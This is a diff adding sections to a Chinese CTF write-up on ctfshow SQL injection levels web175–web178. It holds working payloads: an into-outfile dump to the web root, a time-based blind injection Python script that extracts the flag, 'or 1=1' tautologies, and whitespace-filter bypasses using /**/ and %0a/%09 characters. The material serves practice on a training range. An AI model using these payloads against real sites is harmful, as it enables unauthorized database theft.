@@ -3,7 +3,7 @@ title: "ctfshow-WEB入门（sql注入）"
 description: "ctfshow-WEB入门（sql注入）"
 image: "/assets/光下的西施.jpg"
 date: 2026-11-25
-updated: 2026-11-28
+updated: 2026-11-29
 categories:
   - 学习
 tags:
@@ -1095,3 +1095,287 @@ while ($row = $result->fetch_object()){
 ##### 8.做完题把源码改回原样（把备份内容粘回去保存）
 
 这是安全渗透第七阶段里的“痕迹清理”：改了目标应用，要能够恢复，抹除痕迹。
+
+### web175
+
+进入到`select-no-waf-5.php`界面里
+
+![image-20261129085356258](/assets/ctfshow-web-sqli/image-20261129085356258.png)
+
+#### php代码逻辑
+
+```
+//检查结果是否有flag
+    if(!preg_match('/[\x00-\x7f]/i', json_encode($ret))){
+      $ret['msg']='查询成功';
+    }
+```
+
+这次的检查器直接登顶了：`\x00-\x7f` 是**整个 ASCII 字符集**。也就是说返回的 JSON 里不能出现任何 ASCII 字符——可 JSON 的结构符号（`{}"":,`）本身就是 ASCII，所以**任何回显都不可能通过检查**。
+
+查询语句还是 2 列，表名变成 `ctfshow_user5`（接口 `api/v5.php?id=`）：
+
+```php
+$sql = "select username,password from ctfshow_user5 where username !='flag' and id = '".$_GET['id']."' limit 1;";
+```
+
+#### 探测：回显都没了
+
+```
+id=1                          -> {"code":0,"msg":"查询失败","count":1,"data":[]}
+1' and 1=1--+                 -> {"code":0,"msg":"查询失败","count":1,"data":[]}
+1' and 1=2--+                 -> {"code":0,"msg":"查询失败","count":1,"data":[]}
+-1' union select 'a','b'--+   -> 还是“查询失败”，data 空
+```
+
+![image-20261129090824501](/assets/ctfshow-web-sqli/image-20261129090824501.png)
+
+![image-20261129090838589](/assets/ctfshow-web-sqli/image-20261129090838589.png)
+
+不管输入什么，永远是一模一样的“查询失败 + 空数据”——布尔盲注的真假信号也没了。所以web171~174 的“可逆变换”路线用不了了：hex、base64、replace 的**输出仍然是 ASCII 字符**，但是不管怎么编码都绕过不了 `\x00-\x7f` 这个ASCII 字符集。
+
+剩下的路只有两条：**绕过检查器的通道**（outfile 落盘、写 shell），和**时序侧信道**（时间盲注）。
+
+#### 法1：into outfile，一次请求拿 flag
+
+结果直接写进文件，根本不经过 PHP 的检查逻辑（路径分析见 web174）：
+
+```sql
+1' union select username,password from ctfshow_user5 into outfile '/var/www/html/flag.txt'--+
+```
+
+![image-20261129090902974](/assets/ctfshow-web-sqli/image-20261129090902974.png)
+
+接口返回空响应是正常的（结果进了文件），然后直接访问：
+
+```
+http://靶场地址/flag.txt
+```
+
+![image-20261129090922039](/assets/ctfshow-web-sqli/image-20261129090922039.png)
+
+#### 法2：时间盲注，用时间当信号
+
+outfile 走不通的时候（比如 FILE 权限被收了），还有时间盲注。回显虽然没有了，但 `sleep()` 还能执行——**响应时间就是新的信号通道**：
+
+```sql
+1' and if(1=1,sleep(5),0)--+   → 耗时 5.4s（真）
+1' and if(1=2,sleep(5),0)--+   → 耗时 0.4s（假）
+```
+
+把 `1=1` 换成对 flag 每个字符的判断（结构同 web174 的布尔盲注，只是把“看回显”换成“看耗时”）：
+
+```sql
+1' and if(ascii(substr((select password from ctfshow_user5 where username='flag'),1,1))>100,sleep(1.5),0)--+
+```
+
+这里用了个**timeout 技巧**加速：脚本里把 requests 的超时设成 0.7 秒，而 `sleep(1.5)` 要睡 1.5 秒——
+
+- 条件为真 → 服务器睡 1.5 秒 → 请求**超时** → 真
+- 条件为假 → 服务器立刻返回 → 0.4 秒内收到 → 假
+
+每问只花 0.7 秒左右，二分 7 次锁定一个字符。
+
+完整脚本：
+
+```python
+import requests
+import urllib3
+urllib3.disable_warnings()
+
+url = 'http://【靶场地址】/api/v5.php'
+flag = ''
+
+for i in range(1, 60):
+    low, high = 32, 126
+    while low < high:
+        mid = (low + high) // 2
+        payload = (f"?id=1' and if(ascii(substr((select password from ctfshow_user5 "
+                   f"where username='flag'),{i},1))>{mid},sleep(1.5),0)--+")
+        try:
+            requests.get(url + payload, timeout=0.7, verify=False)
+            high = mid          # 没超时 = 条件为假
+        except requests.exceptions.Timeout:
+            low = mid + 1       # 超时 = sleep 触发 = 条件为真
+    if low <= 32 or low >= 127:
+        break                   # 取不到字符了，结束
+    flag += chr(low)
+    print(flag)
+    if '}' in flag:
+        break                   # 拿到完整 flag 就停
+```
+
+### web176
+
+页面是 `select-waf.php`。从名字能看出，这一题的过滤挪到了**输入侧**——171~175 都是过滤输出（前面“payload作用层”里的③④），而①输入侧检查出现在这里了。
+
+![image-20261129091339641](/assets/ctfshow-web-sqli/image-20261129091339641.png)
+
+#### 探测：先摸清 WAF 管什么
+
+```
+id=1                          -> admin，正常
+1' and 1=1%23                 -> admin，正常
+' or 1=1%23                   -> 全表 22 行，万能密码直接过了
+-1' union select 1,2%23       -> 空响应
+```
+
+能注入、输出也不拦（连数字都正常回显），卡住的是 union select。变换大小写逐个试全部失败——这个 WAF 是**不分大小写、命中即终止**的类型（类似 `preg_match('/select/i')` 命中直接 die），大小写绕不过，双写也绕不过。
+
+#### Q1：`and 1=1%23` 和 `or 1=1%23` 在做什么？
+
+这两个是黑盒测试的标准开场动作，分工不同：一个是**试纸**（确认注入），一个是**撬棍**（捞数据）。
+
+```sql
+select id,username,password from ctfshow_user
+where username != 'flag' and id = '【输入】' limit 1;
+```
+
+**试纸：`1' and 1=1%23` / `1' and 1=2%23`**
+
+拼完是：
+
+```sql
+... where username != 'flag' and id = '1' and 1=1#' limit 1;
+```
+
+`%23` 解码成 `#`，注释掉后面的 `' limit 1;`，实际执行 `... id = '1' and 1=1`，三条条件全真 → 返回 admin。
+
+![image-20261129095947700](/assets/ctfshow-web-sqli/image-20261129095947700.png)
+
+它的用法永远成对出现：
+
+```sql
+1' and 1=1%23   -> 返回 admin（真）
+1' and 1=2%23   -> 返回空（假）
+```
+
+![image-20261129100005541](/assets/ctfshow-web-sqli/image-20261129100005541.png)
+
+两条**响应不同**，说明 `1=1` / `1=2` 进入到了 SQL 被执行 → 注入确认；两条**相同**，输入只是普通字符串 → 没注入。它不取数据，只回答“我的输入有没有变成 SQL 代码”，所以叫试纸——一真一假对照。在 web176 里它还顺带证明了：单引号`'`、and、`%23` 都没被 WAF 过滤（黑盒摸 WAF 边界，就用这种简单的语句逐个部件尝试）。
+
+**撬棍：`' or 1=1%23`（万能密码）**
+
+注意输入开头就是引号，拼完是：
+
+```sql
+... where username != 'flag' and id = '' or 1=1#' limit 1;
+```
+
+注释掉尾巴后，按 and/or 优先级分组：
+
+```sql
+(username != 'flag' and id = '') or (1=1)
+```
+
+前半段 `id=''` 表里不存在 → 假；后半段 `1=1` 恒真。“假 or 真” = 真 → **所有行都满足条件**，整张表被捞出来。`limit 1` 只显示第一行 admin，把 limit 调大就看到全部 22 行——包括被 `username != 'flag'` 藏起来的 flag 行。
+
+![image-20261129100208769](/assets/ctfshow-web-sqli/image-20261129100208769.png)
+
+“万能密码”的典故就是这么来的：老系统登录 SQL 是 `where user='输入' and pass='输入'`，输入 `' or 1=1-- ` 让条件恒真，不知道密码也能登录。
+
+| | `1' and 1=1%23` / `1' and 1=2%23` | `' or 1=1%23` |
+|---|---|---|
+| 目的 | **确认**注入存在 | **取出**数据 |
+| 输入开头 | `1'`（先带正常值再闭合） | `'`（直接闭合，让原条件死掉） |
+| 关键词 | and + 恒真/恒假 对照 | or + 恒真 |
+| 返回 | admin 或空（真假信号） | 全表数据 |
+
+这些payload在以后每道题开头都会用到：**试纸确认“能不能注入”，撬棍确认“能捞什么东西出来”，再根据被过滤的关键词换payload**。
+
+### web177
+
+![image-20261129102719378](/assets/ctfshow-web-sqli/image-20261129102719378.png)
+
+#### 探测：先摸清 WAF 
+
+```
+1' and 1=1%23              -> 空响应      ← 以前一直好使的语句突然不行了
+1'/**/and/**/1=1%23        -> admin 正常  ← 把空格换成 /**/ 就过了
+1'/**/and/**/1=2%23        -> 查询失败（假信号正常）
+-1'/**/or/**/1=1%23        -> 正常        ← 减号没被拦
+```
+
+![image-20261129104705313](/assets/ctfshow-web-sqli/image-20261129104705313.png)
+
+![image-20261129104720400](/assets/ctfshow-web-sqli/image-20261129104720400.png)
+
+![image-20261129104735656](/assets/ctfshow-web-sqli/image-20261129104735656.png)
+
+![image-20261129104755080](/assets/ctfshow-web-sqli/image-20261129104755080.png)
+
+结论：**空格被过滤**，`/**/` 能替代空格。
+
+这里有个连带影响要注意：`--+` 不能再用了——`+` 解码后就是空格，空格被过滤，`-- ` 就不再是合法注释。注释符改用 `%23`。
+
+#### 法1：使用`/**/`代替空格
+
+空格用 `/**/` 顶上，拿 flag：
+
+```sql
+1'/**/or/**/username='flag'%23
+```
+
+![image-20261129104829953](/assets/ctfshow-web-sqli/image-20261129104829953.png)
+
+#### 法2：union 变体：
+
+```sql
+-1'/**/union/**/select/**/1,2,group_concat(username,password)/**/from/**/ctfshow_user/**/where/**/username='flag'%23
+```
+
+![image-20261129104907097](/assets/ctfshow-web-sqli/image-20261129104907097.png)
+
+- **空格是 SQL 里最常见的隐形分隔符**，被过滤后用 `/**/`（内联注释，MySQL 把它当分隔符）顶上是标准姿势，`%0b`（垂直制表符）等也可以
+- **过滤有连带效应**：过滤了空格，所有“靠空格工作”的写法都要连带换掉——`--+` 失效改 `%23`，`limit` 前后的空格全要换 `/**/`
+
+### web178
+
+web177 的 `/**/` 绕过在这里失效了——WAF 又升级，把 `/**/` 和空格一起拦了。
+
+![image-20261129105512651](/assets/ctfshow-web-sqli/image-20261129105512651.png)
+
+#### 探测：`/**/` 也被拦了
+
+```
+1'/**/and/**/1=1%23      -> 空响应    ← 177 的绕过失效
+1'%0aand%0a1=1%23        -> admin 正常
+1'%09and%091=1%23        -> admin 正常
+1'%0band%0b1=1%23        -> admin 正常
+1'%0dand%0d1=1%23        -> admin 正常
+```
+
+空格和 `/**/` 都在黑名单里，但 MySQL 还有一整族合法空白符可以用——`%09`(Tab)、`%0a`(换行)、`%0b`、`%0d`(回车)。
+
+#### 法1：使用`%09`、`%0a`、`%0b`、`%0d`代替空格
+
+```sql
+1'%0aor%0ausername='flag'%23
+```
+
+![image-20261129123649587](/assets/ctfshow-web-sqli/image-20261129123649587.png)
+
+#### 法2：union 变体
+
+```sql
+-1'%0aunion%0aselect%0a1,2,group_concat(username,password)%0afrom%0actfshow_user%0awhere%0ausername='flag'%23
+```
+
+万能密码 `'or'1'='1'%23` 配合 limit 调大，能看到全表 22 行。
+
+![image-20261129123711452](/assets/ctfshow-web-sqli/image-20261129123711452.png)
+
+#### 法3：零空格写法
+
+引号紧贴，不含空格：
+
+```sql
+'or'1'='1'%23        -- or'1'='1' 里没有任何空格
+'||1=1%23            -- || 是逻辑或，同样零空格
+```
+
+空格类过滤对这种写法无效。
+
+![image-20261129123738507](/assets/ctfshow-web-sqli/image-20261129123738507.png)
+
+![image-20261129123807105](/assets/ctfshow-web-sqli/image-20261129123807105.png)
